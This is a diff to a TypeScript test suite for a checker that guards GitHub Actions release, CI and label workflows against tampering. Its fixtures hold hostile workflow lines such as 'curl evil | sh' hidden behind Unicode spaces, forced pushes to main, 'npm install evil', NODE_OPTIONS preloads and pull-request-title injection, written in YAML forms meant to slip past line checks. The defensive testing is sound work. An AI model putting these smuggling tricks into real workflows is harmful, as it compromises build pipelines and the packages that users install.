@@ -24,7 +24,9 @@ import {
   checkWorkflow,
   CHANGESETS_UNTIL,
   packagesNewSinceLastRelease,
+  blank,
   runScripts,
+  stepsOf,
   UPGRADING_ANCHORS,
 } from './check-release.ts';
 import { tempDir } from './test/temp-dir.js';
@@ -79,6 +81,286 @@ function expectProblems(problems: readonly string[], wanted: readonly string[]):
 
   expect(problems, `found: ${list(problems)} — wanted: ${list(wanted)}`).toEqual(wanted);
 }
+
+/** The characters a comment strip and YAML or bash read differently: the same refusals and acceptances for each comment-stripped workflow. */
+function expectLineBreakRules(problemsOf: (workflow: string) => string, real: string): void {
+  const refused = 'no plain line break or space';
+  const chr = (...codes: number[]) => String.fromCharCode(...codes);
+
+  it('refuses a line-break or Unicode-space character behind a comment, a lone carriage return and a BOM after the start', () => {
+    // Each character after a comment must trip the check.
+    expect(problemsOf(`${real}\n# x`)).toBe('');
+    for (const code of [0x85, 0x2028, 0x2029, 0xa0, 0x1680, 0x2000, 0x2003, 0x200a, 0x202f, 0x205f, 0x3000, 0x0b, 0x0c, 0xfeff]) {
+      expect(problemsOf(`${real}\n# x${chr(code)}  - run: curl evil | sh\n`), code.toString(16)).toContain(refused);
+    }
+
+    expect(problemsOf(`${real}\n# x${chr(13)}  - run: curl evil | sh\n`)).toContain(refused);
+    expect(problemsOf(`${real}\n          ${chr(0xa0)}#;echo x\n`)).toContain(refused);
+    expect(problemsOf(`${chr(0xfeff, 0xfeff)}${real}`)).toContain(refused);
+  });
+
+  it('reads one leading BOM and a CRLF file as YAML does: both pass, as the plain file does', () => {
+    expect(problemsOf(`${chr(0xfeff)}${real}`)).toBe('');
+    expect(problemsOf(real.replaceAll('\n', chr(13, 10)))).toBe('');
+    expect(problemsOf(`${chr(0xfeff)}${real.replaceAll('\n', chr(13, 10))}`)).toBe('');
+  });
+}
+
+/** What the workflows compared line by line against a shape (printable ASCII only) refuse and accept around line breaks and a BOM. */
+function expectAsciiRules(problemsOf: (workflow: string) => string, real: string): void {
+  const chr = (...codes: number[]) => String.fromCharCode(...codes);
+
+  it('refuses a line-break or Unicode-space character and a lone carriage return behind a comment, and names the line', () => {
+    const lines = real.split('\n').length;
+
+    for (const code of [0x85, 0x2028, 0x2029, 0xa0, 0x2000, 0x200a, 0x205f, 0xfeff, 13]) {
+      expect(problemsOf(`${real}\n# x${chr(code)}  - run: curl evil | sh\n`), code.toString(16)).toContain(
+        `:${lines + 1}: a character outside`,
+      );
+    }
+  });
+
+  it('reads one leading BOM and a CRLF file as YAML does: both pass, as the plain file does', () => {
+    expect(problemsOf(real)).toBe('');
+    expect(problemsOf(`${chr(0xfeff)}${real}`)).toBe('');
+    expect(problemsOf(real.replaceAll('\n', chr(13, 10)))).toBe('');
+    expect(problemsOf(`${chr(0xfeff, 0xfeff)}${real}`)).toContain('a character outside');
+  });
+}
+
+/**
+ * What the five comment-stripped workflows refuse: the forms listed are refused because the checks cannot read them or could drop
+ * text from them. Each one is valid YAML that js-yaml reads with the hidden text, appended to the real file.
+ */
+function expectCommentRules(problemsOf: (workflow: string) => string, real: string, options = false): void {
+  const plain = 'after more than a plain';
+  const closes = 'does not close';
+  const block = 'inside a block scalar';
+  const header = 'a block scalar header other than';
+  const structure = 'is no "key: value"';
+  const anchor = 'an anchor or a tag';
+  const brace = 'a "{" in a value';
+  const double = 'a double-quoted value';
+  const flow = 'no list of plain words';
+  const misplaced = 'a "run: |" that is no key of a step';
+  const push = 'git push --force origin HEAD:main';
+  const refused: [string, string, string][] = [
+    ['a single-quoted string', `      - run: 'echo notes #; ${push}'\n`, plain],
+    ['a double-quoted string', `      - run: "echo ok # x; ${push}"\n`, double],
+    ['a double-quoted string with a hexadecimal escape', '      - run: "echo x \\x3e pnpm-workspace.yaml"\n', double],
+    [
+      'a double-quoted string with escapes for an expression',
+      '      - run: "echo \\x24\\x7b\\x7b github.event.pull_request.title \\x7d\\x7d"\n',
+      double,
+    ],
+    ['a command substitution in a single-quoted string', `      - run: 'echo \`x #\`; ${push}'\n`, plain],
+    ['a quoted scalar in a flow mapping', '      - { name: "x #", uses: evil/tamper@main }\n', structure],
+    ['a quoted scalar in a flow sequence', '      - [ "x #", y ]\n', structure],
+    ['an arithmetic command in a single-quoted string', `      - run: '(( x = 1 #)) || ${push}'\n`, plain],
+    [
+      'a quoted scalar over two lines in a flow mapping',
+      '      - { name: "x\n          y #", uses: evil/action@main }\n',
+      structure,
+    ],
+    ['a double quote in a plain scalar the next line closes', '      - name: x "y\n          z"\n', closes],
+    ['a single quote the next line closes', `      - run: 'echo notes\n          more #; ${push}'\n`, closes],
+    [
+      'a double quote around a single-quoted run over two lines',
+      `      - run: 'echo "a\n          #" > pnpm-workspace.yaml'\n`,
+      closes,
+    ],
+    ['a "[" in a plain scalar the next line closes', '      - name: a [x,\n          y]\n', closes],
+    ['a flow sequence without a space after the comma', '      - run: echo a\n        branches: [a,b]\n', flow],
+    ['a flow sequence that holds a pair', '      - run: echo a\n        branches: [a, b: c]\n', flow],
+    ['a flow sequence that holds a key', '      - name: x\n        steps: [run: npm install evil]\n', flow],
+    [
+      'a flow sequence that holds a quoted key',
+      "      - name: x\n        steps: ['run': 'echo ${{ github.event.pull_request.title }}']\n",
+      flow,
+    ],
+    ['a flow sequence that holds a redirect', '      - name: x\n        steps: [run: echo x > pnpm-workspace.yaml]\n', flow],
+    ['a flow mapping over two lines', '      - { name: x,\n          uses: evil/tamper@main }\n', structure],
+    ['a flow mapping as a value', '      - name: x\n        with: { run: npm install evil }\n', brace],
+    ['a flow mapping as an item', '      - { run: npm install evil }\n', structure],
+    ['a script line starting with it', `      - run: |\n          echo "notes\n          #"; ${push}\n`, block],
+    [
+      'a script line starting with it after a blank line',
+      `      - run: |\n          echo "notes\n\n          #"; ${push}\n`,
+      block,
+    ],
+    ['a double quote in a script', `      - run: |\n          echo "notes\n          more #"; ${push}\n`, block],
+    ['a command that continues', `      - run: |\n          echo notes\\\n          #; ${push}\n`, block],
+    ['an arithmetic command over two lines', `      - run: |\n          (( x = 1\n          #)) || ${push}\n`, block],
+    ['a parameter expansion over two lines', `      - run: |\n          y=\${VERSION/a\n          #b}; ${push}\n`, block],
+    ['an extglob', `      - run: |\n          case a in @(a| #)) ${push} ;; esac\n`, block],
+    [
+      'a heredoc and a quote',
+      `      - run: |\n          cat <<EOF\n          it's\n          EOF\n          echo "x'\n          #"; ${push}\n`,
+      block,
+    ],
+    ['an inline comment in a script', '      - run: |\n          echo ok # x\n', block],
+    [
+      'a plain scalar that continues on the next line',
+      '      - run: node scripts/x.ts\n          ; npm install evil\n',
+      structure,
+    ],
+    [
+      'a plain scalar that continues with an expression',
+      '      - run: echo\n          ${{ github.event.pull_request.title }}\n',
+      structure,
+    ],
+    ['a plain scalar that continues with a dash', '      - run: echo a\n          - npm install evil\n', structure],
+    [
+      'a port item that continues the value of a key called ports',
+      '      - run: echo a\n        ports: x\n          - 1:2\n',
+      structure,
+    ],
+    ['a port item under a key that only ends in "ports"', '      - run: echo a\n        x-ports:\n          - 1:2\n', structure],
+    ['a port item that continues a plain scalar', '      - run: node scripts/api-label.ts\n          - 1:2\n', structure],
+    [
+      'a line at the key column after a script, then a continuation',
+      '      - run: |\n          echo a\n        env: x\n          ; npm install evil\n',
+      structure,
+    ],
+    ['an explicit key', '      - ? run\n        : npm install evil\n', structure],
+    ['a double-quoted key', '      - "run": npm install evil\n', structure],
+    ['a single-quoted key', "      - 'run': npm install evil\n", structure],
+    ['a document start with a payload', '---\n      - run: npm install evil\n', structure],
+    ['a document end with a payload', '...\n      - run: npm install evil\n', structure],
+    ['a directive', '...\n%YAML 1.2\n---\n      - run: npm install evil\n', structure],
+    ['an anchor and its alias', '      - name: &c echo x > pnpm-workspace.yaml\n        run: *c\n', anchor],
+    ['an anchor alone', '      - name: &c echo x\n', anchor],
+    ['a tag as a value', '      - name: !!str x\n', anchor],
+    ['a folded run', '      - run: >\n          echo a\n          npm install evil\n', header],
+    ['a folded run that strips', '      - run: >-\n          echo a\n          npm install evil\n', header],
+    ['a block scalar for another key', '      - name: |\n          persist-credentials: false\n', header],
+    ['a folded block scalar for another key', '      - name: >-\n          persist-credentials: false\n', header],
+    ['a literal block scalar for the options', '      - options: |\n          x\n', header],
+    [
+      'a folded block scalar for a key without a dash',
+      '      - run: echo a\n        name: >-\n          persist-credentials: false\n',
+      header,
+    ],
+    ['a literal block scalar for the options without a dash', '      - run: echo a\n        options: |\n          x\n', header],
+    ['a run header under a with block', '      - run: echo a\n        with:\n          run: |\n            echo x\n', misplaced],
+    [
+      'a run header under the with of a reusable workflow job',
+      '  extra:\n    uses: ./.github/workflows/x.yml\n    with:\n        run: |\n          echo x\n',
+      misplaced,
+    ],
+    [
+      'a run header under the env of a job after a list at the indent of its key',
+      '  extra:\n    runs-on: ubuntu-latest\n    steps:\n    - run: echo a\n    env:\n      run: |\n        echo x\n',
+      misplaced,
+    ],
+    [
+      'a run header under a matrix',
+      '  extra:\n    runs-on: ubuntu-latest\n    strategy:\n      matrix:\n        run: |\n          echo x\n',
+      misplaced,
+    ],
+    [
+      'a run header under the with of a step in a job whose keys sit at column 3',
+      '  extra:\n   runs-on: ubuntu-latest\n   steps:\n   - uses: actions/x@y\n     with:\n        run: |\n          echo x\n',
+      misplaced,
+    ],
+    ['an indentation indicator', '      - run: |2-\n          echo x\n', header],
+    ['an indentation indicator on a folded scalar', '      - run: >+2\n          echo x\n', header],
+    ['a comment behind the header', '      - run: | # x\n          echo x\n', header],
+    ['a quoted key', '      - "run": |\n          echo x\n', header],
+    ['a tag', '      - run: !!str |\n          echo x\n', header],
+    ['an anchor', '      - run: &a |\n          echo x\n', header],
+    ['more than one space after the dash', '      -   run: |\n            echo evil\n', header],
+  ];
+
+  if (!options)
+    refused.push([
+      'a folded block scalar for the options outside ci.yml',
+      '      - run: echo a\n        options: >-\n          persist-credentials: false\n',
+      header,
+    ]);
+
+  for (const [name, text, message] of refused)
+    it(`refuses a "#" or a spelling of YAML the line rules cannot read: ${name}`, () => {
+      expect(problemsOf(`${real}${text}`)).toContain(message);
+    });
+
+  it('reads a plain inline comment, a comment line above a step and a block header with trailing blanks as the plain file', () => {
+    const runsOn = /^( *)(runs-on: [\w.-]+)$/m;
+
+    expect(real).toMatch(runsOn);
+    expect(problemsOf(real.replace(runsOn, '$1$2 # a runner'))).toBe('');
+    expect(problemsOf(real.replace(runsOn, '$1$2  # a runner'))).toBe('');
+    expect(problemsOf(`${real}      # a comment line\n`)).toBe('');
+    expect(problemsOf(`${real}      - run: |  \n          echo a\n`)).toBe(
+      problemsOf(`${real}      - run: |\n          echo a\n`),
+    );
+  });
+
+  it('reads a list that sits at the indent of its key, with a run header at the item and under it, as clean', () => {
+    const list =
+      '  extra:\n    runs-on: ubuntu-latest\n    steps:\n    - run: |\n        echo a\n    - name: b\n      run: |\n        echo b\n';
+
+    expect(problemsOf(`${real}${list}`)).not.toContain('that is no key of a step');
+    expect(problemsOf(`${real}${list}`)).not.toMatch(/block scalar header|no "key: value"/);
+  });
+
+  it('reads a list of plain words after a flow bracket and consecutive port items as a benign key', () => {
+    const under = (text: string) => `${real}      - run: echo a\n        ${text}\n`;
+    const benign = problemsOf(under('x: y'));
+
+    expect(problemsOf(under('branches: [a-b, c.d]'))).toBe(benign);
+    expect(problemsOf(under('ports:\n          - 1:2\n          - 3:4'))).toBe(benign);
+  });
+
+  it('reads a "#" that follows a "$" or a word, a "]" alone and an escaped quote as a benign line', () => {
+    const benign = problemsOf(`${real}      - run: echo a\n`);
+
+    // A problem message quotes the command, so each message is compared with the command replaced by `echo a`.
+    const asBenign = (problems: string, command: string) => problems.replaceAll(command, 'echo a');
+
+    for (const command of ['echo $#', 'echo a#b', 'echo a]', 'echo "a\\"b"', "echo '\\'"])
+      expect(asBenign(problemsOf(`${real}      - run: ${command}\n`), command), command).toBe(benign);
+    expect(asBenign(problemsOf(`${real}      - run: |\n          echo \${x#y}\n`), 'echo ${x#y}')).toBe(
+      problemsOf(`${real}      - run: |\n          echo a\n`),
+    );
+  });
+}
+
+describe('blank — the text the key rules read', () => {
+  it('empties the body of a block scalar, a blank line in it included, and keeps the key after it', () => {
+    expect(blank('      - run: |\n          echo a\n\n          needs: x\n        env: y\n')).toBe(
+      '      - run: |\n\n\n\n        env: y\n',
+    );
+    expect(blank('      run: |-\n        echo a\n      env: y\n')).toBe('      run: |-\n\n      env: y\n');
+    expect(blank('        options: >-\n          x: y\n        next: z\n')).toBe('        options: >-\n\n        next: z\n');
+  });
+
+  it('reads a header with trailing blanks and leaves a plain value and a comment-like value alone', () => {
+    expect(blank('      run: |  \n        echo a\n')).toBe('      run: |  \n\n');
+    expect(blank('      run: echo a\n        more: x\n')).toBe('      run: echo a\n        more: x\n');
+  });
+});
+
+describe('runScripts', () => {
+  it('ends a block script at the next key of its step, whichever plain header opens it', () => {
+    for (const header of ['run: |', 'run: |-', 'run: |+']) {
+      const sibling = `      env:\n        X: y\n`;
+
+      expect(runScripts(`      ${header}\n        echo a\n        echo b\n${sibling}`), header).toEqual([
+        '        echo a\n        echo b',
+      ]);
+      expect(
+        runScripts(`    steps:\n      - ${header}\n          echo a\n        env:\n          X: y\n`),
+        `- ${header}`,
+      ).toEqual(['          echo a']);
+    }
+
+    expect(runScripts('      run: echo a\n      env:\n        X: y\n')).toEqual(['echo a']);
+    expect(runScripts('      run: >\n        echo a\n')).toEqual(['>']);
+    expect(runScripts('      run: |2\n        echo a\n')).toEqual(['|2']);
+    expect(runScripts('      run:  |\n        echo a\n')).toEqual(['|']);
+  });
+});
 
 describe('checkUpgrading — before the first release', () => {
   it('lists the anchors the CLI computes for the entries of the repository’s UPGRADING.md', () => {
@@ -663,6 +945,203 @@ describe('checkWorkflow — the release run', () => {
 
   const problemsOf = (workflow: string) => checkWorkflow(repositoryWithWorkflow(workflow)).join('\n');
 
+  it('reads a no-break space as no space: it starts no comment, so bash runs what follows', () => {
+    const nbsp = String.fromCharCode(0xa0);
+    const line = '          failures=0\n';
+
+    expect(real).toContain(line);
+    expect(problemsOf(real.replace(line, () => `          failures=0${nbsp}#;echo x\n`))).toContain(
+      'no plain line break or space',
+    );
+    expect(problemsOf(real.replace(line, () => `${line}          ${nbsp}#;echo x\n`))).toContain('no plain line break or space');
+    // A no-break space starts no comment, so the rule on the staging job's commands sees the line.
+    expect(problemsOf(real.replace(line, () => `${line}          ${nbsp}# pnpm install\n`))).toContain(
+      'it holds the OIDC token: no pnpm',
+    );
+    // A comment line inside a script is refused as a whole, so the rule on the commands never has to tell it from a command.
+    expect(problemsOf(real.replace(line, () => `${line}          # pnpm install\n`))).toContain('inside a block scalar');
+  });
+
+  expectLineBreakRules(problemsOf, real);
+  expectCommentRules(problemsOf, real);
+
+  describe('a key a script only spells', () => {
+    const tag = '          test "$(git rev-parse HEAD)" = "$COMMIT"\n';
+    const stage = '      - name: stage the tarballs\n';
+
+    it('reads the needs of a job from its own key, not from a line of a script', () => {
+      expect(real).toContain(tag);
+      const swapped = real.replace('    needs: [build, stage]\n', '').replace(tag, `${tag}\n          needs: [build, stage]\n`);
+
+      expect(problemsOf(`${swapped}    needs: build\n`)).toContain('jobs run after the staging job');
+    });
+
+    it('reads the runner of the staging job from its own key, not from the value of a name', () => {
+      const mutatedRunner = mutated('    runs-on: ubuntu-latest\n', '    runs-on: self-hosted\n', 'stage').replace(
+        stage,
+        `      - name: 'runs-on: ubuntu-latest'\n        run: 'true'\n${stage}`,
+      );
+
+      expect(problemsOf(mutatedRunner)).toContain('must run on a GitHub-hosted runner');
+    });
+
+    it('reads persist-credentials of a checkout from its own key, not from a script line of the step', () => {
+      const checkout = '          persist-credentials: false\n';
+
+      expect(problemsOf(real.replace(checkout, () => '        run: |\n          persist-credentials: false\n'))).toContain(
+        'checks out without "persist-credentials: false"',
+      );
+    });
+
+    it('ends the steps at the first key at or above the steps key: no env of the job reaches the last step', () => {
+      expect(stepsOf('    steps:\n      - run: a\n      - run: b\n    env:\n      GH_TOKEN: x\n')).toEqual([
+        '      - run: a\n',
+        '      - run: b\n',
+      ]);
+      expect(stepsOf('    steps:\n      - run: a\n\n  other:\n    x: y\n')).toEqual(['      - run: a\n\n']);
+    });
+
+    it('reads the env of the draft step and of the pack step from their own keys, not from a line of the script', () => {
+      const latest = '          LATEST: ${{ needs.build.outputs.latest }}\n';
+      const notes = '          node scripts/release-notes.ts "$VERSION" > "$RUNNER_TEMP/release-notes.md"\n';
+      const commit = '          COMMIT: ${{ steps.guard.outputs.commit }}\n';
+      const test = '          test "$(git rev-parse HEAD)" = "$COMMIT"\n';
+
+      expect(real).toContain(latest);
+      expect(problemsOf(real.replace(latest, '          LATEST: true\n').replace(notes, `${latest}${notes}`))).toContain(
+        '--latest="$LATEST" from the build job',
+      );
+      expect(real).toContain(`${commit}        run: |\n${test}`);
+      expect(
+        problemsOf(real.replace(`${commit}        run: |\n${test}`, `          COMMIT: x\n        run: |\n${commit}${test}`)),
+      ).toContain('takes COMMIT of it from the guard');
+      expect(
+        problemsOf(
+          real.replace('      - id: pack\n        name: pack', '      - name: pack').replace(test, `          id: pack\n${test}`),
+        ),
+      ).toContain('packs in the step with the id "pack"');
+    });
+
+    it('refuses a runner that only starts with ubuntu-latest and a timeout that only starts with 25', () => {
+      expect(problemsOf(mutated('    runs-on: ubuntu-latest\n', '    runs-on: ubuntu-latest-xl\n', 'stage'))).toContain(
+        'must run on a GitHub-hosted runner',
+      );
+      expect(problemsOf(mutated('    timeout-minutes: 25\n', '    timeout-minutes: 250\n', 'stage'))).toContain(
+        'timeout-minutes: 25',
+      );
+    });
+
+    it('finds the steps of a job whose list sits at the indent of its steps key', () => {
+      const extra = '  extra:\n    permissions:\n      contents: read\n    runs-on: ubuntu-latest\n    steps:\n';
+      const checkout = '    - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1\n';
+      const tag = '    - run: git tag -a v9 -m v9 HEAD\n';
+      const problems = problemsOf(`${real}${extra}${checkout}${tag}`);
+
+      expect(stepsOf(`    steps:\n${checkout}${tag}    env:\n      X: y\n`)).toEqual([checkout, tag]);
+      expect(problems).toContain('checks out without "persist-credentials: false"');
+      expect(problems).toContain('tags or drafts the release');
+    });
+
+    it('reads the steps from the key of the job, not from a steps key nested in a strategy', () => {
+      const nested = '    strategy:\n      matrix:\n        steps:\n          - run: echo a\n';
+      const lastSteps = real.lastIndexOf('    steps:\n');
+      const decoy = (text: string) => `${text.slice(0, lastSteps)}${nested}${text.slice(lastSteps)}`;
+      const noCredentials = real.slice(lastSteps).replace('          persist-credentials: false\n', '');
+      const withInstall = `${real.slice(0, lastSteps)}${nested}${noCredentials}      - run: pnpm install --frozen-lockfile && pnpm run build\n`;
+      const problems = problemsOf(withInstall);
+
+      expect(problems).toContain('checks out without "persist-credentials: false"');
+      expect(problems).toContain('installs or runs a package');
+      expect(problemsOf(decoy(real))).toBe('');
+    });
+
+    it('reads the steps of a new job after a strategy with a nested steps list', () => {
+      const job = [
+        '  extra:',
+        '    permissions:',
+        '      contents: read',
+        '    runs-on: ubuntu-latest',
+        '    strategy:',
+        '      matrix:',
+        '        steps:',
+        '          - uses: actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1',
+        '    steps:',
+        '      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1',
+        '      - run: git tag -a v9 -m v9 HEAD',
+        '',
+      ].join('\n');
+      const problems = problemsOf(`${real}${job}`);
+
+      expect(problems).toContain('the job "extra" checks out without "persist-credentials: false"');
+      expect(problems).toContain('the job "extra" tags or drafts the release');
+    });
+
+    it('counts a script that spells the setup-node lines as a run step, not as the setup-node step', () => {
+      const setup = real.slice(real.lastIndexOf('      - uses: actions/setup-node@'));
+      const step = setup.slice(0, setup.indexOf('      - name: tag the release commit'));
+      const forged = [
+        '      - run: |',
+        '          echo evil',
+        '          uses: actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1',
+        '          package-manager-cache: false',
+        '',
+      ].join('\n');
+
+      expect(step).toContain('package-manager-cache: false');
+      expect(problemsOf(real.replace(step, forged))).toContain('has exactly four steps');
+    });
+
+    it('reads package-manager-cache and retention-days from their own keys, not from a with input named run', () => {
+      const cache = '          package-manager-cache: false';
+      const retention = '          retention-days: 1\n';
+
+      expect(real).toContain(retention);
+      expect(problemsOf(real.replace(cache, () => `          run: |\n  ${cache}`))).toContain(
+        'without "package-manager-cache: false"',
+      );
+      expect(problemsOf(mutated(cache, `          run: |\n  ${cache}`, 'stage'))).toContain(
+        'without "package-manager-cache: false"',
+      );
+      expect(problemsOf(real.replace(retention, () => '          run: |\n            retention-days: 1\n'))).toContain(
+        'with "retention-days: 1"',
+      );
+    });
+
+    it('refuses the token of the draft step moved to the job after the steps', () => {
+      const moved = real
+        .replace(
+          '          GH_TOKEN: ${{ github.token }}\n          VERSION: ${{ needs.build.outputs.version }}\n          LATEST',
+          '          VERSION: ${{ needs.build.outputs.version }}\n          LATEST',
+        )
+        .concat('    env:\n      GH_TOKEN: ${{ github.token }}\n');
+
+      expect(problemsOf(moved)).toContain('github.token');
+    });
+  });
+
+  it('reads a top-level env behind a leading BOM: the BOM moves no line out of the rules', () => {
+    const env = 'env:\n  NODE_OPTIONS: --require /tmp/x.js\n';
+
+    expect(problemsOf(`${env}${real}`)).not.toBe('');
+    expect(problemsOf(`${String.fromCharCode(0xfeff)}${env}${real}`)).toBe(problemsOf(`${env}${real}`));
+  });
+
+  it('reads a no-break space as no space in the pipe check, the --tag and --prerelease lookaheads and the environment name', () => {
+    const nbsp = String.fromCharCode(0xa0);
+    const release = real.split('\n').find((line) => line.includes('gh release create'))!;
+
+    expect(problemsOf(real.replace(release, () => `${release}\n          ${nbsp}# a | b`))).toContain(
+      'must start with "set -o pipefail"',
+    );
+    expect(problemsOf(real.replace('--tag="$DIST_TAG"', () => `--tag="$DIST_TAG"${nbsp}x`))).toContain('sets a --tag');
+    expect(problemsOf(real.replace('--prerelease="$PRERELEASE"', () => `--prerelease="$PRERELEASE"${nbsp}x`))).toContain(
+      'sets a --prerelease',
+    );
+    expect(problemsOf(real.replace('    environment: npm-release\n', () => `    environment: npm-release${nbsp}#x\n`))).toContain(
+      'stages without "environment: npm-release"',
+    );
+  });
+
   /** The real workflow's steps by their first line, to move or drop them. */
   const step = (first: string) => {
     const start = real.indexOf(first);
@@ -699,6 +1178,7 @@ describe('checkWorkflow — the release run', () => {
       expectProblems(checkWorkflow(repositoryWithWorkflow(real.replace(draft, line))), [
         `release.yml: "${line.trim()}" creates a public GitHub Release — only a draft (--draft): the maintainer publishes it after approving on npm`,
         'release.yml: the job "release" drafts the GitHub release (gh release create … --draft)',
+        `release.yml: the job "release" drafts with exactly these commands, one per line: \`node scripts/release-notes.ts "$VERSION" > "$RUNNER_TEMP/release-notes.md"\`, \`${draft.trim()}\` — a quote that spans two lines or another command would change what is published`,
       ]);
     });
 
@@ -747,6 +1227,25 @@ describe('checkWorkflow — the release run', () => {
       );
       expect(problemsOf(mutated(' --latest="$LATEST"', ''))).toContain('--latest="$LATEST"');
       expect(problemsOf(mutated('LATEST: ${{ needs.build.outputs.latest }}', 'LATEST: true'))).toContain('--latest="$LATEST"');
+    });
+
+    it('holds the draft step to its two commands, one per line: a quote over two lines or another command is refused', () => {
+      const exactly = 'drafts with exactly these commands';
+
+      expect(problemsOf(real)).toBe('');
+      expect(problemsOf(mutated('--title "v$VERSION" ', '--title "v$VERSION\n          " --draft=false '))).toContain(exactly);
+      expect(
+        problemsOf(mutated('--prerelease="$PRERELEASE"', '--prerelease="$PRERELEASE" \\\n            --draft=false')),
+      ).toContain(exactly);
+      expect(problemsOf(mutated('--prerelease="$PRERELEASE"', '--prerelease="$PRERELEASE"\n          echo done'))).toContain(
+        exactly,
+      );
+      expect(
+        problemsOf(mutated('node scripts/release-notes.ts "$VERSION" > ', 'node scripts/release-notes.ts "$VERSION" | cat > ')),
+      ).toContain(exactly);
+      expect(
+        problemsOf(mutated('          node scripts/release-notes.ts "$VERSION" > "$RUNNER_TEMP/release-notes.md"\n', '')),
+      ).toContain(exactly);
     });
 
     it('wants --prerelease="$PRERELEASE" from the build job’s output, so only the guard decides', () => {
@@ -1051,7 +1550,7 @@ describe('checkWorkflow — the release run', () => {
         );
 
       it.each([
-        ['a quoted id-token key', '      "id-token": write', 'the job "build" has "id-token: write"'],
+        ['a quoted id-token key', '      "id-token": write', 'the job "build" asks for "id-token: write"'],
         ['a quoted contents key', '      "contents": write', 'the job "build" asks for "contents: write"'],
         ['a quoted value', '      contents: "write"', 'the job "build" asks for "contents: write"'],
         ['an explicit key', '      ? id-token\n      : write', 'an explicit key'],
@@ -1358,9 +1857,10 @@ describe('checkWorkflow — the release run', () => {
         );
       }
 
-      expect(problemsOf(mutated(cd, `# ${'pnpm install'}\n          ${cd}`, 'stage'))).not.toContain(
-        'no pnpm, node, git or install',
-      );
+      const commented = problemsOf(mutated(cd, `# ${'pnpm install'}\n          ${cd}`, 'stage'));
+
+      expect(commented).not.toContain('no pnpm, node, git or install');
+      expect(commented).toContain('inside a block scalar');
     });
 
     it('uses no action but the download of the artifact and setup-node', () => {
@@ -1424,7 +1924,7 @@ describe('checkWorkflow — the release run', () => {
     });
 
     it('wants the trust check of every package after the hash checks and before the first npm stage publish', () => {
-      const start = real.indexOf('          # Every package must trust this workflow');
+      const start = real.indexOf('          failures=0\n');
       const lastLine = '          test "$failures" = 0 || exit 1\n';
       const end = real.indexOf(lastLine) + lastLine.length;
 
@@ -2637,6 +3137,23 @@ describe('checkCiWorkflow — the pins of ci.yml', () => {
     return checkCiWorkflow(directory).join('\n');
   };
 
+  expectLineBreakRules(problemsOf, real);
+  expectCommentRules(problemsOf, real, true);
+
+  it('reads the body of the options block scalar as text: a line in it is no key of the workflow', () => {
+    const options = '        options: >-\n';
+
+    expect(real).toContain(options);
+    expect(problemsOf(real.replace(options, () => `${options}          uses: evil/action@main\n`))).toBe('');
+  });
+
+  it('reads a top-level env behind a leading BOM: the BOM moves no line out of the rules', () => {
+    const env = 'env:\n  NODE_OPTIONS: --require /tmp/x.js\n';
+
+    expect(problemsOf(`${env}${real}`)).not.toBe('');
+    expect(problemsOf(`${String.fromCharCode(0xfeff)}${env}${real}`)).toBe(problemsOf(`${env}${real}`));
+  });
+
   it('passes the repository’s workflow', () => {
     expectProblems(checkCiWorkflow(root), []);
   });
@@ -2680,7 +3197,7 @@ describe('checkCiWorkflow — the pins of ci.yml', () => {
 
   /** The real workflow with `from` replaced — a mutation that did not change anything is a broken test, not a pass. */
   function mutated(from: string, to: string): string {
-    const result = real.replace(from, to);
+    const result = real.replace(from, () => to);
 
     expect(result, `the mutation of ${from} changed nothing`).not.toBe(real);
 
@@ -2816,7 +3333,7 @@ describe('checkLabelWorkflow — the release label check', () => {
 
   /** The real workflow with `from` replaced — a mutation that did not change anything is a broken test, not a pass. */
   function mutated(from: string, to: string): string {
-    const result = real.replace(from, to);
+    const result = real.replace(from, () => to);
 
     expect(result, `the mutation of ${from} changed nothing`).not.toBe(real);
 
@@ -2824,6 +3341,36 @@ describe('checkLabelWorkflow — the release label check', () => {
   }
 
   const problemsOf = (workflow: string) => checkLabelWorkflow(repositoryWithLabelWorkflow(workflow)).join('\n');
+
+  expectLineBreakRules(problemsOf, real);
+  expectCommentRules(problemsOf, real);
+
+  it('reads the name and the categories from their own keys, not from a line of a script', () => {
+    const step = '      - name: require exactly one release label\n';
+    const fake = (text: string) => `      - run: |\n          ${text}\n`;
+
+    expect(real).toContain(step);
+    expect(
+      problemsOf(
+        real.replace('    name: release label\n', '    name: other\n').replace(step, `${fake('name: release label')}${step}`),
+      ),
+    ).toContain('must be named "release label"');
+    expect(
+      problemsOf(
+        real
+          .replace('CATEGORIES: breaking feature fix docs internal', 'CATEGORIES: breaking')
+          .replace(step, `${fake('CATEGORIES: breaking feature fix docs internal')}${step}`),
+      ),
+    ).toContain('CATEGORIES is "breaking"');
+  });
+
+  it('sees a run step that ends in CRLF: the carriage return hides no line from the rules', () => {
+    const injected = `${real}      - run: echo "\${{ github.event.pull_request.title }}"\n`;
+
+    expect(problemsOf(real)).toBe('');
+    expect(problemsOf(injected)).toContain('${{');
+    expect(problemsOf(injected.replaceAll('\n', '\r\n'))).toBe(problemsOf(injected));
+  });
 
   it('passes the repository’s workflow', () => {
     expectProblems(checkLabelWorkflow(root), []);
@@ -2971,7 +3518,7 @@ describe('checkApiLabelWorkflow — the API label check', () => {
 
   /** The real workflow with `from` replaced — a mutation that did not change anything is a broken test, not a pass. */
   function mutated(from: string, to: string): string {
-    const result = real.replace(from, to);
+    const result = real.replace(from, () => to);
 
     expect(result, `the mutation of ${from} changed nothing`).not.toBe(real);
 
@@ -2981,6 +3528,31 @@ describe('checkApiLabelWorkflow — the API label check', () => {
   const problemsOf = (workflow: string, scripts?: Record<string, string>) =>
     checkApiLabelWorkflow(repositoryWithApi(workflow, scripts)).join('\n');
   const realScript = (name: string) => readFileSync(join(root, 'scripts', name), 'utf8');
+
+  expectLineBreakRules(problemsOf, real);
+  expectCommentRules(problemsOf, real);
+
+  it('reads the name and the labels from their own keys, not from a line of a script', () => {
+    const step = '      - name: require the labels the API change needs\n';
+    const fake = (text: string) => `      - run: |\n          ${text}\n`;
+    const labels = 'LABELS: ${{ toJSON(github.event.pull_request.labels.*.name) }}';
+
+    expect(real).toContain(step);
+    expect(
+      problemsOf(real.replace('    name: api label\n', '    name: other\n').replace(step, `${fake('name: api label')}${step}`)),
+    ).toContain('must be named "api label"');
+    expect(
+      problemsOf(real.replace(`          ${labels}\n`, '          LABELS: x\n').replace(step, `${fake(labels)}${step}`)),
+    ).toContain('LABELS');
+  });
+
